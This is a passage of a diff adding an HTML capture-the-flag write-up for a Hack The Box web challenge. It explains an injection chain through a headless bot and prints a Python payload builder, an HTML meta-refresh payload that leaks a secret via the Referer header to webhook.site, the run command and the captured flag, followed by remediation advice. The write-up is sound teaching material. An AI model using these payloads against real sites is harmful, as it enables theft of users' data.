+              <tr><td><code>Content-Type: text/plain</code> with <code>path=...</code></td><td>500</td></tr>
+              <tr><td><code>Content-Type: application/x-www-form-urlencoded</code> (even empty)</td><td>302</td></tr>
+            </tbody>
+          </table>
+        </div>
+
+        <p>
+          Chrome adds <code class="inline">Origin: http://localhost:3000</code> to the POST, and the
+          request arrives over the container's loopback interface. The server then builds and visits:
+        </p>
+
+        <figure class="code">
+          <figcaption class="code-head"><span>the privileged URL</span></figcaption>
+          <pre><code class="language-http">http://localhost:3000/destinations?name=&lt;url-encoded STAGE2&gt;&amp;flag=&lt;url-encoded FLAG&gt;</code></pre>
+        </figure>
+
+        <p>
+          The flag is now a query parameter on a page whose HTML is partly attacker-controlled through
+          <code class="inline">name</code>.
+        </p>
+      </section>
+
+      <section class="section" id="bug3">
+        <p class="eyebrow">Bug III · Referer leak</p>
+        <h2>Getting the flag off the box</h2>
+
+        <p>
+          <code class="inline">/destinations</code> uses the same renderer but does not escape its input:
+        </p>
+
+        <figure class="code">
+          <figcaption class="code-head"><span>controllers.js — destinations</span></figcaption>
+          <pre><code class="language-javascript">const destinations = (req, res) =&gt; {
+  const { name = 'Explorer' } = req.query;
+  const template = fs.readFileSync(path.join(VIEWS_DIR, 'destinations.html'), 'utf-8');
+  res.send(renderTemplate(template, { name }));   // name is not escaped
+};</code></pre>
+        </figure>
+
+        <p>
+          <code class="inline">name</code> is reflected raw into the <code class="inline">&lt;title&gt;</code>
+          and the <code class="inline">&lt;h1&gt;</code>. The CSP is strict, but it does not stop a leak:
+        </p>
+
+        <ul>
+          <li><code class="inline">default-src 'none'</code> and <code class="inline">connect-src 'self'</code> do not govern top-level navigation.</li>
+          <li>There is no <code class="inline">navigate-to</code> directive; <code class="inline">form-action 'self'</code> only covers forms.</li>
+          <li><code class="inline">frame-src 'none'</code> blocks iframes, but a full-page navigation is not a frame.</li>
+        </ul>
+
+        <p>Stage 2 payload:</p>
+
+        <figure class="code">
+          <figcaption class="code-head"><span>x-carta-auth-key value</span></figcaption>
+          <pre><code class="language-html">&lt;/title&gt;&lt;meta name="referrer" content="unsafe-url"&gt;
+&lt;meta http-equiv="refresh" content="0;url=https://&lt;CALLBACK&gt;/flagleak"&gt;</code></pre>
+        </figure>
+
+        <p>
+          <code class="inline">&lt;/title&gt;</code> breaks out of the title element in
+          <code class="inline">&lt;head&gt;</code>, so the injected metas are honored. The meta refresh
+          navigates the top-level page out to the callback. Chrome's default referrer policy for
+          cross-origin navigations is <code class="inline">strict-origin-when-cross-origin</code>, which
+          sends only <code class="inline">http://localhost:3000/</code> (confirmed during testing).
+          The injected <code class="inline">unsafe-url</code> meta forces the full URL instead.
+        </p>
+
+        <p>Observed at the callback:</p>
+
+        <figure class="code">
+          <figcaption class="code-head"><span>Referer header</span></figcaption>
+          <pre><code class="language-http">http://localhost:3000/destinations?name=%3C%2Ftitle%3E...&amp;flag=HTB%7BWH3N_N0NC3S_W4ND3R_TH3_R3F_W1LL_SCR34M%7D</code></pre>
+        </figure>
+      </section>
+
+      <section class="section" id="itinerary">
+        <p class="eyebrow">Itinerary</p>
+        <h2>The route the flag takes</h2>
+        <p>
+          Two Chromium instances matter. Bot A is the visit I trigger from outside; Bot B is the
+          one the server launches when Bot A's fetch hits the privileged branch.
+        </p>
+
+        <ol class="route">
+          <li>
+            <div class="node" aria-hidden="true">1</div>
+            <div>
+              <div class="actor">Attacker</div>
+              <p><code class="inline">POST /report</code> with <code class="inline">path=postcard?secret=&lt;stage1&gt;</code>. The request comes from the internet, so it takes the else branch.</p>
+            </div>
+          </li>
+          <li>
+            <div class="node" aria-hidden="true">2</div>
+            <div>
+              <div class="actor">Server</div>
+              <p><code class="inline">botVisit("http://localhost:3000/" + path)</code>.</p>
+            </div>
+          </li>
+          <li>
+            <div class="node" aria-hidden="true">3</div>
+            <div>
+              <div class="actor">Bot A <span class="badge badge-bot">Chromium</span></div>
+              <p>Loads the postcard. The replacement-string payload executes inside the nonce-trusted script.</p>
+            </div>
+          </li>
+          <li>
+            <div class="node" aria-hidden="true">4</div>
+            <div>
+              <div class="actor">Bot A</div>
+              <p><code class="inline">fetch("/report", …)</code> with the stage 2 header. Loopback ✓, Origin ✓, header present ✓.</p>
+            </div>
+          </li>
+          <li>
+            <div class="node" aria-hidden="true">5</div>
+            <div>
+              <div class="actor">Server · privileged branch</div>
+              <p><code class="inline">botVisit("/destinations?name=&lt;stage2&gt;&amp;flag=&lt;FLAG&gt;")</code>.</p>
+            </div>
+          </li>
+          <li>
+            <div class="node" aria-hidden="true">6</div>
+            <div>
+              <div class="actor">Bot B <span class="badge badge-bot">Chromium</span></div>
+              <p>Renders the unescaped name. The meta referrer and refresh navigate to the callback with the full URL.</p>
+            </div>
+          </li>
+          <li>
+            <div class="node" aria-hidden="true">7</div>
+            <div>
+              <div class="actor">Callback</div>
+              <p>The <code class="inline">Referer</code> header contains the flag as a query parameter.</p>
+            </div>
+          </li>
+        </ol>
+      </section>
+
+      <section class="section" id="exploit">
+        <p class="eyebrow">Exploit</p>
+        <h2>The payload builder</h2>
+        <p>
+          The key function encodes a runtime string for the JS template literal so it survives
+          <code class="inline">escape()</code> and the replacement-pattern expansion. Backticks,
+          quotes, angle brackets, ampersands and dollars become <code class="inline">\xNN</code>
+          escapes; the browser decodes them at runtime.
+        </p>
+
+        <figure class="code">
+          <figcaption class="code-head"><span>solve.py — core</span></figcaption>
+          <pre><code class="language-python">def js_template_string(s):
+    """Runtime string -&gt; JS template-literal source that survives escape()
+    and String.replace pattern expansion."""
+    out = []
+    for ch in s:
+        if ch == "\\": out.append("\\\\")
+        elif ch == "`": out.append("\\x60")
+        elif ch == "$": out.append("\\x24")
+        elif ch == '"': out.append("\\x22")
+        elif ch == "'": out.append("\\x27")
+        elif ch == "&lt;": out.append("\\x3c")
+        elif ch == "&gt;": out.append("\\x3e")
+        elif ch == "&amp;": out.append("\\x26")
+        else: out.append(ch)
+    return "".join(out)
+
+
+def stage2_payload():
+    return ('&lt;/title&gt;&lt;meta name="referrer" content="unsafe-url"&gt;'
+            f'&lt;meta http-equiv="refresh" content="0;url={WEBHOOK}"&gt;')
+
+
+def stage1_secret():
+    code = ("fetch(`/report`,{method:`POST`,"
+            "headers:{[`x-carta-auth-key`]:`" + js_template_string(stage2_payload()) + "`,"
+            "[`content-type`]:`application/x-www-form-urlencoded`},"
+            "body:`path=destinations`})")
+    return "$`;" + code + "//"</code></pre>
+        </figure>
+
+        <p>Usage — any callback URL that logs full requests works:</p>
+
+        <figure class="code">
+          <figcaption class="code-head">
+            <span>run</span>
+            <button class="copy" type="button" id="copy-run" data-copy="#run-cmd">Copy</button>
+          </figcaption>
+          <pre><code class="language-bash" id="run-cmd">TARGET=http://&lt;challenge-host&gt;:&lt;port&gt; \
+WEBHOOK=https://webhook.site/&lt;your-token&gt;/flagleak \
+python3 solve.py</code></pre>
+        </figure>
+
+        <p>Verified output against the live instance:</p>
+
+        <figure class="code">
+          <figcaption class="code-head"><span>terminal</span></figcaption>
+          <pre><code class="language-console">[*] target : http://&lt;challenge-host&gt;:&lt;port&gt;
+[*] webhook: https://webhook.site/&lt;token&gt;/flagleak
+[*] triggering bot (POST /report -&gt; postcard?secret=&lt;stage1&gt;)...
+[*] /report status: 200
+[*] polling webhook.site for the callback...
+[+] FLAG: HTB{WH3N_N0NC3S_W4ND3R_TH3_R3F_W1LL_SCR34M}</code></pre>
+        </figure>
+
+        <div class="note">
+          <span class="tag">Callback note</span>
+          <p>
+            A listener on an HTB VPN address only works if the challenge container can route to it;
+            in my setup it could not, so the exploit used webhook.site as the external callback. Any
+            service that shows request headers works the same way.
+          </p>
+        </div>
+      </section>
+
+      <section class="section" id="fixes">
+        <p class="eyebrow">Fixes</p>
+        <h2>What would have broken the chain</h2>
+
+        <div class="fixes">
+          <article class="fix">
+            <span class="label">Renderer</span>
+            <p><strong>Stop treating attacker data as a replacement string.</strong> Use a function replacement — <code class="inline">line.replace(placeholder, () =&gt; value)</code> — or a real template engine with auto-escaping, and escape per context (HTML text, attribute, and JS string via <code class="inline">JSON.stringify</code>).</p>
+            <p>Never interpolate user input into an inline script, nonce'd or not. A nonce protects against injected script elements, not against injection into an existing trusted script body.</p>
+          </article>
+
+          <article class="fix">
+            <span class="label">Authorization</span>
+            <p><strong>Presence is not authentication.</strong> Compare a real, verifiable credential, never trust a client-supplied header as a boundary, and never reflect it into a privileged URL. Prefer a server-side flow with a single-use code delivered in a POST body over putting any secret in a URL.</p>
+          </article>
+
+          <article class="fix">
+            <span class="label">Output encoding</span>
+            <p><strong>Escape <code class="inline">name</code> like the postcard route escapes its fields.</strong> Add <code class="inline">Referrer-Policy: no-referrer</code> (or <code class="inline">same-origin</code>) as defense in depth. CSP is not an exfiltration control, and <code class="inline">navigate-to</code> is not a substitute.</p>
+          </article>
+
+          <article class="fix">
+            <span class="label">Bot navigation</span>
+            <p><strong>Treat the bot as an untrusted browser.</strong> Restrict it to a fixed allowlist of internal routes, assume any page it visits can be attacker-influenced, and keep privileged visits in a separate flow that user input cannot reach.</p>
+          </article>
+
+          <article class="fix">
+            <span class="label">Express 5 body parsing</span>
+            <p><strong>Handle the body defensively.</strong> <code class="inline">const { path } = req.body ?? {}</code> avoids the 500, and unsupported media types should be rejected explicitly. This is robustness, not the root cause.</p>
+          </article>
+        </div>
+      </section>
+
+      <section class="section" id="references">
+        <p class="eyebrow">References</p>
+        <h2>Reading</h2>
+        <ul class="refs">
+          <li><a href="https://app.hackthebox.com/challenges/Nomad%20Notes">Hack The Box — Nomad Notes</a></li>
+          <li><a href="https://developer.mozilla.org/en-US/docs/Web/JavaScript/Reference/Global_Objects/String/replace#specifying_a_string_as_the_replacement">MDN — String.prototype.replace replacement patterns</a></li>
+          <li><a href="https://developer.mozilla.org/en-US/docs/Web/HTTP/CSP">MDN — Content-Security-Policy</a></li>
+          <li><a href="https://www.w3.org/TR/referrer-policy/">W3C — Referrer Policy</a></li>
+          <li><a href="https://expressjs.com/en/guide/migrating-5.html">Express 5 migration guide</a></li>
+        </ul>
+
+        <footer class="footer">
+          <div class="author">
+            <div class="avatar" aria-hidden="true">t</div>
+            <p>
+              <span class="who">Writeup by tac3t</span><br>
+              <a class="where" href="https://github.com/tac3t">github.com/tac3t</a>
+            </p>
+          </div>
+          <p class="fine">
+            Captured on an HTB lab instance. If you republish this while the challenge is active,
+            consider redacting the flag.
+          </p>
+        </footer>
+      </section>
+    </main>
+  </div>
+</div>
+
+<script src="https://cdnjs.cloudflare.com/ajax/libs/highlight.js/11.9.0/highlight.min.js"></script>
+<script>
+(function () {
+  if (window.hljs) {
+    document.querySelectorAll('pre code').forEach(function (el) {
+      try { window.hljs.highlightElement(el); } catch (e) { /* keep plain text */ }
+    });
+  }
+
+  function flash(btn, text) {
+    if (!btn) return;
+    var original = btn.getAttribute('data-label') || btn.textContent;
+    btn.setAttribute('data-label', original);
+    btn.textContent = text;
+    window.setTimeout(function () { btn.textContent = original; }, 1600);
+  }
+
+  document.querySelectorAll('[data-copy]').forEach(function (btn) {
+    btn.addEventListener('click', function () {
+      var target = document.querySelector(btn.getAttribute('data-copy'));
+      if (!target) return;
+      var text = target.textContent;
+      if (navigator.clipboard && navigator.clipboard.writeText) {
+        navigator.clipboard.writeText(text).then(function () {
+          flash(btn, 'Copied');
+        }).catch(function () {
+          selectFallback(target, btn);
+        });
+      } else {
+        selectFallback(target, btn);
+      }
+    });
+  });
+
+  function selectFallback(target, btn) {
+    try {
+      var range = document.createRange();
+      range.selectNodeContents(target);
+      var sel = window.getSelection();
+      sel.removeAllRanges();
+      sel.addRange(range);
+      flash(btn, 'Selected');
+    } catch (e) {
+      flash(btn, 'Copy failed');
+    }
+  }
+})();
+</script>
